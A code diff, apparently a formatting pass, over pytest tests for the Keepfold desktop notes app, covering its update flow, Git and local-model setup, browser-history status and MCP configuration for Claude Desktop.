-        "keepfold": {"command": tool, "args": ["mcp", "--vault", str(vault)]}}}
+    old = {
+        "theme": "dark",
+        "mcpServers": {
+            "other": {"command": "x", "args": ["y"]},
+            "keepfold": {"command": tool, "args": ["mcp", "--vault", str(vault)]},
+        },
+    }
     cfg.write_text(json.dumps(old), encoding="utf-8")
 
     row = next(r for r in status.rows(vault) if r["id"] == "apps")
@@ -2535,10 +3053,14 @@ def test_connect_points_claude_desktop_at_the_installed_keepfold_and_repairs_a_s
     assert wait_job(app)["error"] is None
     got = json.loads(cfg.read_text(encoding="utf-8"))
     assert got["theme"] == "dark" and got["mcpServers"]["other"] == old["mcpServers"]["other"]
-    assert got["mcpServers"]["keepfold"] == {"command": str(exe),
-                                           "args": ["mcp", "--vault", str(vault.resolve())]}
-    assert [json.loads(b.read_text(encoding="utf-8"))
-            for b in cfg.parent.glob(cfg.name + ".keepfold-*.bak")] == [old]
+    assert got["mcpServers"]["keepfold"] == {
+        "command": str(exe),
+        "args": ["mcp", "--vault", str(vault.resolve())],
+    }
+    assert [
+        json.loads(b.read_text(encoding="utf-8"))
+        for b in cfg.parent.glob(cfg.name + ".keepfold-*.bak")
+    ] == [old]
     assert not list(cfg.parent.glob("*.tmp"))
     assert next(r for r in status.rows(vault) if r["id"] == "apps")["state"] != "warn"
 
@@ -2562,17 +3084,26 @@ def _history(vault, last=None, hours=6, login=False, keys=("chrome/Default",)):
     """status.history_row with a browse state imported at `last` (None: never imported)."""
     f = vault / ".keepfold" / "browse" / "state.json"
     f.parent.mkdir(parents=True, exist_ok=True)
-    f.write_text(json.dumps({"sources": dict.fromkeys(keys, {}),
-                             **({"last_run": last} if last else {})}), encoding="utf-8")
-    b = {"available": True, "settings": {"auto_import_hours": hours},
-         "login": {"supported": True, "exists": login}}
+    f.write_text(
+        json.dumps({"sources": dict.fromkeys(keys, {}), **({"last_run": last} if last else {})}),
+        encoding="utf-8",
+    )
+    b = {
+        "available": True,
+        "settings": {"auto_import_hours": hours},
+        "login": {"supported": True, "exists": login},
+    }
     return status.history_row(vault, b, now=datetime(2026, 11, 19, 12, tzinfo=UTC))
 
 
 def _found(monkeypatch, home, *keys):
     from keepfold.browse import sources
-    monkeypatch.setattr(sources, "discover", lambda *a, **k: [
-        sources.Source(*key.split("/"), home / key) for key in keys])
+
+    monkeypatch.setattr(
+        sources,
+        "discover",
+        lambda *a, **k: [sources.Source(*key.split("/"), home / key) for key in keys],
+    )
 
 
 def test_status_browsing_history_row(vault, home, monkeypatch):
@@ -2617,8 +3148,10 @@ def test_status_history_row_through_the_app(app, vault, home, monkeypatch):
     monkeypatch.setattr(status, "login_file", lambda: None)  # the Run key, as on Windows
     f = vault / ".keepfold" / "browse" / "state.json"
     f.parent.mkdir(parents=True, exist_ok=True)
-    f.write_text(json.dumps({"last_run": "2026-01-01T00:00:00Z", "sources": {"edge/Default": {}}}),
-                 encoding="utf-8")
+    f.write_text(
+        json.dumps({"last_run": "2026-01-01T00:00:00Z", "sources": {"edge/Default": {}}}),
+        encoding="utf-8",
+    )
     r = next(r for r in call(app, "GET", "/api/status")[1]["rows"] if r["id"] == "history")
     assert r["state"] == "warn" and r["import"] == ["edge/Default"] and r["login_hint"] is True
     status.run_set("x")
@@ -2628,6 +3161,7 @@ def test_status_history_row_through_the_app(app, vault, home, monkeypatch):
 
 def test_google_activity_html_says_how_many_rows_were_skipped(app, monkeypatch):
     from keepfold.browse import sources, takeout
+
     monkeypatch.setattr(sources, "discover", lambda *a, **k: [])
     path = EXPORTS / "takeout_html" / "Takeout" / "My Activity" / "Search" / "MyActivity.html"
     call(app, "POST", "/api/import/preview", {"source": "google-activity", "path": str(path)})
@@ -2644,13 +3178,20 @@ def test_google_activity_html_says_how_many_rows_were_skipped(app, monkeypatch):
 
 def _release(version=(9, 0, 0)):
     tag = "v" + ".".join(map(str, version))
-    return {"tag": tag, "version": version, "exe_url": "u", "sha_url": "s",
-            "notes_url": f"https://github.com/o/r/releases/tag/{tag}", "exe_size": 32 * 2**20}
+    return {
+        "tag": tag,
+        "version": version,
+        "exe_url": "u",
+        "sha_url": "s",
+        "notes_url": f"https://github.com/o/r/releases/tag/{tag}",
+        "exe_size": 32 * 2**20,
+    }
 
 
 @pytest.fixture
 def github(monkeypatch):
     from keepfold import update
+
     launched = []
     monkeypatch.setattr(update, "current", lambda: "0.1.0")
     monkeypatch.setattr(update, "latest", _release)
@@ -2660,16 +3201,17 @@ def github(monkeypatch):
 
 def test_update_state_and_status_ask_no_one(app, monkeypatch):
     from keepfold import update
+
     monkeypatch.setattr(update, "latest", lambda: pytest.fail("a GET went to GitHub"))
     monkeypatch.setattr(update, "current", lambda: "0.1.0")
-    want = {"current": "0.1.0", "mode": "dev", "ready": None, "auto": True,
-            "previous": None}
+    want = {"current": "0.1.0", "mode": "dev", "ready": None, "auto": True, "previous": None}
     assert call(app, "GET", "/api/update")[1] == want
     assert call(app, "GET", "/api/status")[1]["update"] == want
 
 
 def test_update_check_newer_same_and_errors(app, github, monkeypatch):
     from keepfold import update
+
     assert call(app, "POST", "/api/update/check", {})[0] == 200
     j = wait_job(app)
     r = j["result"]
@@ -2685,6 +3227,7 @@ def test_update_check_newer_same_and_errors(app, github, monkeypatch):
 
     def offline():
         raise update.UpdateError("Could not reach GitHub.")
+
     monkeypatch.setattr(update, "latest", offline)
     call(app, "POST", "/api/update/check", {})
     assert wait_job(app)["error"] == "Could not reach GitHub."
@@ -2699,6 +3242,7 @@ def test_update_apply_refuses_a_dev_install_with_the_command(app, github):
 
 def test_update_apply_downloads_launches_and_quits(app, github, monkeypatch, tmp_path):
     from keepfold import update
+
     got = {}
 
     def download(info, dest, on_progress, cancel):
@@ -2708,6 +3252,7 @@ def test_update_apply_downloads_launches_and_quits(app, github, monkeypatch, tmp
         exe = tmp_path / "KeepfoldSetup.exe"
         exe.write_bytes(b"MZ")
         return exe
+
     monkeypatch.setattr(update, "mode", lambda: "installer")
     monkeypatch.setattr(update, "install_dir", lambda: tmp_path / "Keepfold")
     monkeypatch.setattr(update, "download", download)
@@ -2724,6 +3269,7 @@ def test_update_apply_downloads_launches_and_quits(app, github, monkeypatch, tmp
 
 def test_update_apply_when_already_latest_or_cancelled(app, github, monkeypatch):
     from keepfold import update
+
     monkeypatch.setattr(update, "mode", lambda: "installer")
     monkeypatch.setattr(update, "download", lambda *a: None)  # Cancel
     call(app, "POST", "/api/update/apply", {})
@@ -2746,13 +3292,16 @@ def test_update_check_waiting_release_is_not_ready(app, github, monkeypatch):
     call(app, "POST", "/api/update/check", {})
     r = wait_job(app)["result"]
     assert r["newer"] is False and r["waiting"] is True and "command" not in r
-    assert r["note"] == ("Keepfold 9.0.0 is out; the file for this computer is still being "
-                         "prepared. Try again in half an hour.")
+    assert r["note"] == (
+        "Keepfold 9.0.0 is out; the file for this computer is still being "
+        "prepared. Try again in half an hour."
+    )
 
 
 def test_update_quietly_app_mode_never_downloads(app, github, monkeypatch):
     """D22: on Mac and Linux the background check only notifies; nothing downloads unasked."""
     from types import SimpleNamespace
+
     monkeypatch.setattr(update, "mode", lambda: "app")
     monkeypatch.setattr(update, "download", lambda *a: pytest.fail("downloaded in the background"))
     notes = []
@@ -2779,11 +3328,17 @@ def test_update_apply_app_mode_swaps_and_quits(app, github, monkeypatch, tmp_pat
         got.append((dest, cancel))
         on_progress(12 * 2**20, 32 * 2**20)
         return tmp_path / "Keepfold-9.0.0-macos-arm64.zip"
-    busy = {"busy": [[501, "/Applications/Keepfold.app/Contents/MacOS/keepfold-cli"]],
-            "note": "Keepfold is in use by 1 program (...)."}
+
+    busy = {
+        "busy": [[501, "/Applications/Keepfold.app/Contents/MacOS/keepfold-cli"]],
+        "note": "Keepfold is in use by 1 program (...).",
+    }
     monkeypatch.setattr(update, "download_asset", download_asset)
-    monkeypatch.setattr(update, "install", lambda a, i, close: installs.append(
-        (a, i["version"], close)) or ({} if close else busy))
+    monkeypatch.setattr(
+        update,
+        "install",
+        lambda a, i, close: installs.append((a, i["version"], close)) or ({} if close else busy),
+    )
     call(app, "POST", "/api/update/apply", {})
     r = wait_job(app)["result"]
     assert r["launched"] is False and r["busy"] == busy["busy"] and r["note"] == busy["note"]
@@ -2794,8 +3349,10 @@ def test_update_apply_app_mode_swaps_and_quits(app, github, monkeypatch, tmp_pat
     call(app, "POST", "/api/update/apply", {"close": [501]})
     j = wait_job(app)
     assert j["result"]["launched"] is True and j["cancellable"]
-    assert installs == [(tmp_path / "Keepfold-9.0.0-macos-arm64.zip", (9, 0, 0), []),
-                        (tmp_path / "Keepfold-9.0.0-macos-arm64.zip", (9, 0, 0), [501])]
+    assert installs == [
+        (tmp_path / "Keepfold-9.0.0-macos-arm64.zip", (9, 0, 0), []),
+        (tmp_path / "Keepfold-9.0.0-macos-arm64.zip", (9, 0, 0), [501]),
+    ]
     assert app.stop.wait(5) and github == []  # never the Windows installer
 
 
@@ -2815,6 +3372,7 @@ def test_no_write_access_offers_download(app, github, monkeypatch, tmp_path):
     """Review Focus 3: a standard Mac user cannot change /Applications. Update now offers the
     release page instead of failing, and downloads nothing."""
     from keepfold.app import bundle
+
     monkeypatch.setattr(update, "mode", lambda: "app")
     monkeypatch.setattr(sys, "platform", "darwin")
     mac_app = tmp_path / "Applications" / "Keepfold.app"
@@ -2830,9 +3388,13 @@ def test_no_write_access_offers_download(app, github, monkeypatch, tmp_path):
     assert not app.stop.is_set() and github == []
 
 
-@pytest.mark.parametrize("plat,want", [
-    ("darwin", "Open Keepfold from Applications or Launchpad to reopen it."),
-    ("linux", "Open Keepfold from the app menu to reopen it.")])
+@pytest.mark.parametrize(
+    "plat,want",
+    [
+        ("darwin", "Open Keepfold from Applications or Launchpad to reopen it."),
+        ("linux", "Open Keepfold from the app menu to reopen it."),
+    ],
+)
 def test_reopen_app_mode_per_os(monkeypatch, plat, want):
     monkeypatch.setattr(update, "mode", lambda: "app")
     monkeypatch.setattr(sys, "platform", plat)
@@ -2843,11 +3405,13 @@ def test_reopen_app_mode_per_os(monkeypatch, plat, want):
 def test_open_path_uses_os_opener(monkeypatch, tmp_path, plat, opener):
     """Folders open in Finder or the file manager, not the browser."""
     import webbrowser
+
     ran = []
     monkeypatch.setattr(webbrowser, "open", lambda *a, **k: pytest.fail("opened the browser"))
     monkeypatch.setattr(server, "_open", webbrowser.open)  # the default, not the fakes' recorder
-    monkeypatch.setattr(targets, "_run", lambda args, timeout=300: ran.append((args, timeout))
-                        or (True, ""))
+    monkeypatch.setattr(
+        targets, "_run", lambda args, timeout=300: ran.append((args, timeout)) or (True, "")
+    )
     monkeypatch.setattr(sys, "platform", plat)
     server._open_path(tmp_path)
     assert ran == [([*opener, str(tmp_path)], 10)]
@@ -2856,14 +3420,14 @@ def test_open_path_uses_os_opener(monkeypatch, tmp_path, plat, opener):
 # ---- v7 review A: install, app manager, first run --------------------------------------------
 
 
-def test_quiet_update_prepares_once_notifies_once_and_waits_for_the_click(
-        app, github, monkeypatch):
+def test_quiet_update_prepares_once_notifies_once_and_waits_for_the_click(app, github, monkeypatch):
     """D-20/D22: on Windows too the background check only tells that a newer installer exists
     (once per version), downloads nothing and never applies it; Update now downloads it."""
     from types import SimpleNamespace
 
     from keepfold import update
     from keepfold.app import desktop
+
     got = []
 
     def download(info, dest, on_progress, cancel):
@@ -2871,6 +3435,7 @@ def test_quiet_update_prepares_once_notifies_once_and_waits_for_the_click(
         dest.mkdir(parents=True, exist_ok=True)
         (dest / update.EXE).write_bytes(b"MZ")
         return dest / update.EXE
+
     monkeypatch.setattr(update, "mode", lambda: "installer")
     monkeypatch.setattr(update, "install_dir", lambda: None)
     monkeypatch.setattr(update, "download", lambda *a: pytest.fail("downloaded unasked"))
@@ -2898,6 +3463,7 @@ def test_quiet_update_prepares_once_notifies_once_and_waits_for_the_click(
 
 def test_quiet_update_in_a_dev_install_notes_the_command(app, github, monkeypatch):
     from keepfold import update
+
     monkeypatch.setattr(update, "download", lambda *a: pytest.fail("a dev install downloaded"))
     app.update_quietly()
     assert app.update_ready["command"] == update.command("v9.0.0") and github == []
@@ -2911,6 +3477,7 @@ def test_quiet_update_skipped_while_the_setting_is_off(app, github, monkeypatch)
     """app.update_check false: no GitHub request and no download, read again each pass; the
     Check for updates button still asks. Missing or true: the pass runs."""
     from keepfold import update
+
     asked = []
     real = update.latest
     monkeypatch.setattr(update, "latest", lambda: asked.append(1) or real())
@@ -2965,6 +3532,7 @@ def test_quit_cancels_the_running_job(app):
         job.proc = Proc()
         job.cancelled.wait(5)
         return {"ok": False, "cancelled": job.cancelled.is_set()}
+
     app.jobs.start("Downloading", "setup", run, cancellable=True)
     assert call(app, "POST", "/api/quit", {})[0] == 200
     assert ended.is_set() and app.stop.is_set()
@@ -2998,13 +3566,16 @@ def test_obsidian_is_found_on_macos_only_as_an_installed_app(monkeypatch, tmp_pa
     assert REAL_OBSIDIAN() is True
 
 
-@pytest.mark.parametrize(("ran", "found"), [((True, "md.obsidian.desktop"), True),
-                                            ((True, ""), False), ((False, "no xdg-mime"), False)])
+@pytest.mark.parametrize(
+    ("ran", "found"),
+    [((True, "md.obsidian.desktop"), True), ((True, ""), False), ((False, "no xdg-mime"), False)],
+)
 def test_obsidian_is_found_on_linux_by_its_xdg_handler(monkeypatch, ran, found):
     monkeypatch.setattr(sys, "platform", "linux")
     calls = []
-    monkeypatch.setattr(targets, "_run", lambda args, timeout=300: calls.append(
-        (args, timeout)) or ran)
+    monkeypatch.setattr(
+        targets, "_run", lambda args, timeout=300: calls.append((args, timeout)) or ran
+    )
     assert REAL_OBSIDIAN() is found
     assert calls == [(["xdg-mime", "query", "default", "x-scheme-handler/obsidian"], 5)]
 
@@ -3012,6 +3583,7 @@ def test_obsidian_is_found_on_linux_by_its_xdg_handler(monkeypatch, ran, found):
 def test_search_model_counts_only_a_finished_download(home):
     """A5: a cancelled download (Hugging Face's .incomplete) is not "downloaded"."""
     from keepfold import doctor, semantic
+
     d = semantic.models_dir() / "models--BAAI--bge" / "blobs"
     d.mkdir(parents=True)
     (d / "abc.incomplete").write_bytes(b"half")
@@ -3022,8 +3594,7 @@ def test_search_model_counts_only_a_finished_download(home):
     assert doctor.check_search_model()[0] == "PASS"
 
 
-def test_start_at_login_on_windows_is_a_run_value(monkeypatch, fakes, tmp_path,
-                                                  _no_real_run_key):
+def test_start_at_login_on_windows_is_a_run_value(monkeypatch, fakes, tmp_path, _no_real_run_key):
     """A10: Start at login is an HKCU Run value running the no-console receiver (faked
     registry); the old scheduled task goes on Add, on Remove and at app start."""
     monkeypatch.setattr(sys, "platform", "win32")
@@ -3062,6 +3633,7 @@ def test_a_test_copy_never_changes_windows_start_up_settings(monkeypatch):
     import winreg
 
     from keepfold.app import desktop
+
     writes = []
     for name in ("CreateKey", "SetValueEx", "DeleteValue"):
         monkeypatch.setattr(winreg, name, lambda *a, n=name: writes.append(n))
@@ -3093,6 +3665,7 @@ def test_vault_refused_inside_the_install_folder(app, tmp_path):
     """A3: a vault inside the folder Keepfold is installed in (uninstall empties it) is refused,
     by the app's Setup and by `keepfold init`."""
     from test_cli import run
+
     inst = tmp_path / "Keepfold"
     inst.mkdir()
     (inst / "keepfold-install.txt").write_text("x")
@@ -3104,8 +3677,7 @@ def test_vault_refused_inside_the_install_folder(app, tmp_path):
     assert sorted(p.name for p in inst.iterdir()) == ["keepfold-install.txt"]
 
 
-def test_setup_vault_step_warns_onedrive_and_asks_about_a_moved_vault(app, tmp_path,
-                                                                     monkeypatch):
+def test_setup_vault_step_warns_onedrive_and_asks_about_a_moved_vault(app, tmp_path, monkeypatch):
     """A15: the OneDrive warning is in the job lines; a vault folder that is gone is a
     question ("moved"), not a silently new vault."""
     monkeypatch.setenv("OneDrive", str(tmp_path / "OneDrive"))
@@ -3136,6 +3708,7 @@ def test_git_is_offered_and_doctor_warns_without_it(app, vault, monkeypatch):
     import sys
 
     from keepfold import cli, doctor, session
+
     monkeypatch.setattr(sys, "platform", "win32")
     # no git, and the real which() would ask Windows (_winapi) now, which Linux has not
     monkeypatch.setattr(shutil, "which", lambda c, *a, **k: None)
@@ -3144,23 +3717,42 @@ def test_git_is_offered_and_doctor_warns_without_it(app, vault, monkeypatch):
     monkeypatch.setattr(wizard, "free_space_ok", lambda p, n: (True, ""))
     g = server.App(vault).setup()["git"]
     assert g["found"] is False
-    assert g["install"]["run"] == ["winget", "install", "--id", "Git.Git", "-e", "--scope", "user",
-                                   "--source", "winget", "--disable-interactivity",
-                                   "--accept-package-agreements", "--accept-source-agreements"]
+    assert g["install"]["run"] == [
+        "winget",
+        "install",
+        "--id",
+        "Git.Git",
+        "-e",
+        "--scope",
+        "user",
+        "--source",
+        "winget",
+        "--disable-interactivity",
+        "--accept-package-agreements",
+        "--accept-source-agreements",
+    ]
     assert "Git.Git" in g["install"]["source"] and g["install"]["size"] == "about 70 MB"
     assert g["install"]["license"].startswith("https://")  # shown beside the button
     started, inits = [], []
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (
-        started.append((args, k)), _Proc(b"Successfully installed\n"))[1])
+    monkeypatch.setattr(
+        actions,
+        "_popen",
+        lambda args, **k: (started.append((args, k)), _Proc(b"Successfully installed\n"))[1],
+    )
     # git is found where the installer put it (the app's PATH predates the install)
     monkeypatch.setattr(session, "git_exe", lambda: "C:\\Users\\me\\Programs\\Git\\cmd\\git.exe")
-    monkeypatch.setattr(cli, "_init", lambda root, default=False: (
-        inits.append((root, default)), (["git init"], [], []))[1])
+    monkeypatch.setattr(
+        cli,
+        "_init",
+        lambda root, default=False: (inits.append((root, default)), (["git init"], [], []))[1],
+    )
     call(app, "POST", "/api/setup/git", {})
     job = wait_job(app)
     assert job["section"] == "setup" and job["result"]["ok"]
     assert job["result"]["lines"][-2:] == [
-        "git init", "Git is installed and your notes folder's history has started."]
+        "git init",
+        "Git is installed and your notes folder's history has started.",
+    ]
     assert [(r.resolve(), d) for r, d in inits] == [(vault.resolve(), False)]
     assert "Quit Keepfold" not in json.dumps(job)
     assert started[0][0] == g["install"]["run"] and "creationflags" in started[0][1]
@@ -3179,14 +3771,20 @@ def test_git_user_scope_failure_offers_the_admin_install(app, vault, monkeypatch
     import sys
 
     from keepfold import cli, session
+
     monkeypatch.setattr(sys, "platform", "win32")
     monkeypatch.setattr(targets, "_which", lambda c: "winget" if c == "winget" else None)
     monkeypatch.setattr(session, "git_exe", lambda: None)
     monkeypatch.setattr(wizard, "free_space_ok", lambda p, n: (True, ""))
     monkeypatch.setattr(cli, "_init", lambda *a, **k: pytest.fail("no git, no init"))
     started = []
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (
-        started.append(args), _Proc(b"No applicable installer found\n", rc=1))[1])
+    monkeypatch.setattr(
+        actions,
+        "_popen",
+        lambda args, **k: (started.append(args), _Proc(b"No applicable installer found\n", rc=1))[
+            1
+        ],
+    )
     call(app, "POST", "/api/setup/git", {"from": "status"})
     job = wait_job(app)
     r = job["result"]
@@ -3207,17 +3805,23 @@ def test_downloads_check_free_space_first(app, vault, monkeypatch):
     import sys
 
     from keepfold import session
+
     monkeypatch.setattr(sys, "platform", "win32")
     monkeypatch.setattr(targets, "_which", lambda c: f"C:/bin/{c}.exe")
     monkeypatch.setattr(session, "git_exe", lambda: None)
     monkeypatch.setattr(status, "ollama_models", lambda: [])
     asked = []
-    monkeypatch.setattr(wizard, "free_space_ok", lambda p, n: (
-        asked.append(n), (False, "Needs about 2.0 GB; 1.1 GB free on C:."))[1])
-    for path, body, need in (("/api/setup/install", {}, wizard.OLLAMA_BYTES),
-                             ("/api/setup/git", {}, wizard.GIT_BYTES),
-                             ("/api/setup/model", {"model": "2b", "runner": "ollama"}, 2 * 10**9),
-                             ("/api/llm/pull", {"name": "qwen3.5:2b"}, 2 * 10**9)):
+    monkeypatch.setattr(
+        wizard,
+        "free_space_ok",
+        lambda p, n: (asked.append(n), (False, "Needs about 2.0 GB; 1.1 GB free on C:."))[1],
+    )
+    for path, body, need in (
+        ("/api/setup/install", {}, wizard.OLLAMA_BYTES),
+        ("/api/setup/git", {}, wizard.GIT_BYTES),
+        ("/api/setup/model", {"model": "2b", "runner": "ollama"}, 2 * 10**9),
+        ("/api/llm/pull", {"name": "qwen3.5:2b"}, 2 * 10**9),
+    ):
         code, js, _, _ = call(app, "POST", path, body)
         assert code == 200 and js == {"disk": "Needs about 2.0 GB; 1.1 GB free on C:."}, path
         assert asked[-1] == need and app.jobs.cur is None, path
@@ -3254,17 +3858,29 @@ def test_free_name_model_size_comes_from_the_registry_on_click(app, monkeypatch)
             raise urllib.error.HTTPError(req.full_url, 404, "not found", {}, None)
         if "offline" in req.full_url:
             raise urllib.error.URLError("no network")
-        return Resp(json.dumps({"config": {"size": 500}, "layers": [
-            {"size": 3_400_000_000}, {"size": 1_000}]}).encode())
+        return Resp(
+            json.dumps(
+                {"config": {"size": 500}, "layers": [{"size": 3_400_000_000}, {"size": 1_000}]}
+            ).encode()
+        )
+
     monkeypatch.setattr(wizard._OPENER, "open", urlopen)
     monkeypatch.setattr(wizard, "_SIZES", {})
     assert call(app, "POST", "/api/llm/size", {"name": "qwen3.5:4b"})[1] == {
-        "name": "qwen3.5:4b", "bytes": 3 * 10**9, "size": "about 3.0 GB", "source": "ollama.com"}
+        "name": "qwen3.5:4b",
+        "bytes": 3 * 10**9,
+        "size": "about 3.0 GB",
+        "source": "ollama.com",
+    }
     assert seen == []  # a Setup model: no request
     js = call(app, "POST", "/api/llm/size", {"name": "llama3.2"})[1]
     assert js["bytes"] == 3_400_001_500 and js["size"] == "about 3.4 GB"
-    assert seen == [("https://registry.ollama.ai/v2/library/llama3.2/manifests/latest",
-                     "application/vnd.docker.distribution.manifest.v2+json")]
+    assert seen == [
+        (
+            "https://registry.ollama.ai/v2/library/llama3.2/manifests/latest",
+            "application/vnd.docker.distribution.manifest.v2+json",
+        )
+    ]
     assert policies == [("registry.ollama.ai",)]  # pinned to the registry's name
     assert wizard.ollama_size("llama3.2") == 3_400_001_500 and len(seen) == 1  # remembered
     wizard.ollama_size("someone/model:7b")
@@ -3284,6 +3900,7 @@ def test_status_git_row_installs_and_llm_row_judges_the_chosen_runner(vault, mon
     import sys
 
     from keepfold import session
+
     monkeypatch.setattr(sys, "platform", "win32")
     monkeypatch.setattr(targets, "_which", lambda c: "winget" if c == "winget" else None)
     monkeypatch.setattr(session, "git_exe", lambda: None)
@@ -3297,16 +3914,29 @@ def test_status_git_row_installs_and_llm_row_judges_the_chosen_runner(vault, mon
     assert status.git_row()["state"] == "ok" and "install" not in status.git_row()
 
     def llm(runner, ollama, loaded=(), lms=None, model="qwen3.5:2b"):
-        monkeypatch.setattr(status, "llm", lambda quick=False: {
-            "enabled": True, "runner": runner, "model": model, "loaded": list(loaded),
-            "ollama": ollama, "lms": lms, "server_port": None})
+        monkeypatch.setattr(
+            status,
+            "llm",
+            lambda quick=False: {
+                "enabled": True,
+                "runner": runner,
+                "model": model,
+                "loaded": list(loaded),
+                "ollama": ollama,
+                "lms": lms,
+                "server_port": None,
+            },
+        )
         r = status.llm_row()
         return r["state"], r["value"]
+
     monkeypatch.setattr(status, "lms_models", lambda: [])
     # LM Studio chosen: Ollama answering with other models does not make it ok
     assert llm("lmstudio", ["llama3:8b"], lms="C:/lms.exe") == ("warn", "LM Studio, qwen3.5:2b")
     assert llm("lmstudio", None, loaded=["qwen3.5:2b"], lms="C:/lms.exe") == (
-        "ok", "LM Studio, qwen3.5:2b")
+        "ok",
+        "LM Studio, qwen3.5:2b",
+    )
     monkeypatch.setattr(status, "lms_models", lambda: [{"key": "qwen3.5:2b", "name": "Q"}])
     assert llm("lmstudio", None, lms="C:/lms.exe")[0] == "ok"  # it loads when needed
     # Ollama chosen: ok only when Ollama holds the model, even with LM Studio installed
@@ -3317,31 +3947,88 @@ def test_status_git_row_installs_and_llm_row_judges_the_chosen_runner(vault, mon
     assert llm("auto", ["QWEN3.5:2B"]) == ("ok", "Ollama, qwen3.5:2b")
 
 
-@pytest.mark.parametrize(("enabled", "runner", "ollama", "lms", "model", "value", "detail"), [
-    (False, "auto", ["llama3:8b"], None, None, "Ollama, no model chosen", "Off. Optional"),
-    (False, "auto", None, None, None, "none running, no model chosen", "Off. Optional"),
-    (True, "auto", ["llama3:8b"], None, None, "Ollama, no model chosen",
-     "On, but no model is chosen. Open Local model to choose one."),
-    (True, "ollama", None, None, None, "Ollama, no model chosen", "On, but no model is chosen."),
-    (True, "auto", None, None, "q:2b", "none running, q:2b",
-     "On, but neither Ollama nor LM Studio is running."),
-    (True, "ollama", None, None, "q:2b", "Ollama, q:2b", "On, but Ollama is not running."),
-    (True, "lmstudio", None, None, "q:2b", "LM Studio, q:2b",
-     "On, but LM Studio is not on this computer."),
-    (True, "ollama", ["llama3:8b"], None, "q:2b", "Ollama, q:2b",
-     "On, but Ollama does not have q:2b. Open Local model to get it"),
-    (True, "lmstudio", None, "C:/lms.exe", "q:2b", "LM Studio, q:2b",
-     "On, but LM Studio does not have q:2b."),
-    (True, "ollama", ["q:2b"], None, "q:2b", "Ollama, q:2b", "On: sorts your browsing"),
-])
-def test_status_llm_row_says_what_is_true(monkeypatch, enabled, runner, ollama, lms, model,
-                                          value, detail):
+@pytest.mark.parametrize(
+    ("enabled", "runner", "ollama", "lms", "model", "value", "detail"),
+    [
+        (False, "auto", ["llama3:8b"], None, None, "Ollama, no model chosen", "Off. Optional"),
+        (False, "auto", None, None, None, "none running, no model chosen", "Off. Optional"),
+        (
+            True,
+            "auto",
+            ["llama3:8b"],
+            None,
+            None,
+            "Ollama, no model chosen",
+            "On, but no model is chosen. Open Local model to choose one.",
+        ),
+        (
+            True,
+            "ollama",
+            None,
+            None,
+            None,
+            "Ollama, no model chosen",
+            "On, but no model is chosen.",
+        ),
+        (
+            True,
+            "auto",
+            None,
+            None,
+            "q:2b",
+            "none running, q:2b",
+            "On, but neither Ollama nor LM Studio is running.",
+        ),
+        (True, "ollama", None, None, "q:2b", "Ollama, q:2b", "On, but Ollama is not running."),
+        (
+            True,
+            "lmstudio",
+            None,
+            None,
+            "q:2b",
+            "LM Studio, q:2b",
+            "On, but LM Studio is not on this computer.",
+        ),
+        (
+            True,
+            "ollama",
+            ["llama3:8b"],
+            None,
+            "q:2b",
+            "Ollama, q:2b",
+            "On, but Ollama does not have q:2b. Open Local model to get it",
+        ),
+        (
+            True,
+            "lmstudio",
+            None,
+            "C:/lms.exe",
+            "q:2b",
+            "LM Studio, q:2b",
+            "On, but LM Studio does not have q:2b.",
+        ),
+        (True, "ollama", ["q:2b"], None, "q:2b", "Ollama, q:2b", "On: sorts your browsing"),
+    ],
+)
+def test_status_llm_row_says_what_is_true(
+    monkeypatch, enabled, runner, ollama, lms, model, value, detail
+):
     """The Local model row names the runner that is set or running and says in plain words
     what is missing: a model, a running runner, LM Studio itself, or the model in it."""
     monkeypatch.setattr(status, "lms_models", lambda: [])
-    monkeypatch.setattr(status, "llm", lambda quick=False: {
-        "enabled": enabled, "runner": runner, "model": model, "loaded": [],
-        "ollama": ollama, "lms": lms, "server_port": None})
+    monkeypatch.setattr(
+        status,
+        "llm",
+        lambda quick=False: {
+            "enabled": enabled,
+            "runner": runner,
+            "model": model,
+            "loaded": [],
+            "ollama": ollama,
+            "lms": lms,
+            "server_port": None,
+        },
+    )
     r = status.llm_row()
     assert r["value"] == value and r["detail"].startswith(detail), r
     assert "no runner" not in r["detail"]
@@ -3352,6 +4039,7 @@ def test_installer_wording(app, monkeypatch):
     import shutil
 
     from keepfold import doctor, update
+
     _, _, raw, _ = call(app, "GET", f"/manage?t={app.token}", token=False)
     assert b"Run keepfold app again to reopen it." in raw and b"{{REOPEN}}" not in raw
     monkeypatch.setattr(update, "mode", lambda: "installer")
@@ -3375,10 +4063,15 @@ def test_a_second_launch_opens_the_running_app(vault, monkeypatch):
     """A11: ~/.keepfold/app.json names the running app; a stale file is ignored. The browser app
     has no window to show, so a second launch opens its page in the browser."""
     from keepfold.app import desktop, launch
+
     daytime(monkeypatch)
     lines: list[str] = []
-    t = threading.Thread(target=server.run, args=(vault,),
-                         kwargs={"open_browser": False, "echo": lines.append}, daemon=True)
+    t = threading.Thread(
+        target=server.run,
+        args=(vault,),
+        kwargs={"open_browser": False, "echo": lines.append},
+        daemon=True,
+    )
     t.start()
     for _ in range(100):
         if lines:
@@ -3394,9 +4087,16 @@ def test_a_second_launch_opens_the_running_app(vault, monkeypatch):
     assert opened == [url]
     port, token = int(url.split(":")[2].split("/")[0]), url.split("?t=")[1]
     c = http.client.HTTPConnection("127.0.0.1", port, timeout=10)
-    c.request("POST", "/api/quit", body=b"{}", headers={
-        "Host": f"127.0.0.1:{port}", "X-Keepfold-Token": token,
-        "Content-Type": "application/json"})
+    c.request(
+        "POST",
+        "/api/quit",
+        body=b"{}",
+        headers={
+            "Host": f"127.0.0.1:{port}",
+            "X-Keepfold-Token": token,
+            "Content-Type": "application/json",
+        },
+    )
     assert c.getresponse().status == 200
     t.join(15)
     assert not server.state_file().exists() and server.running_url() is None
@@ -3408,10 +4108,17 @@ def test_a_second_launch_opens_the_running_app(vault, monkeypatch):
 
 def test_the_launcher_log_never_holds_the_key(monkeypatch, capsys):
     from keepfold.app import desktop, launch
+
     seen = {}
     monkeypatch.setattr(server, "running_url", lambda: None)
-    monkeypatch.setattr(desktop, "run", lambda root, hidden, echo, smoke: (
-        echo("Keepfold app: http://127.0.0.1:8790/?t=Abc-_123"), seen.setdefault("ok", 1)))
+    monkeypatch.setattr(
+        desktop,
+        "run",
+        lambda root, hidden, echo, smoke: (
+            echo("Keepfold app: http://127.0.0.1:8790/?t=Abc-_123"),
+            seen.setdefault("ok", 1),
+        ),
+    )
     launch.main()
     out = capsys.readouterr().out
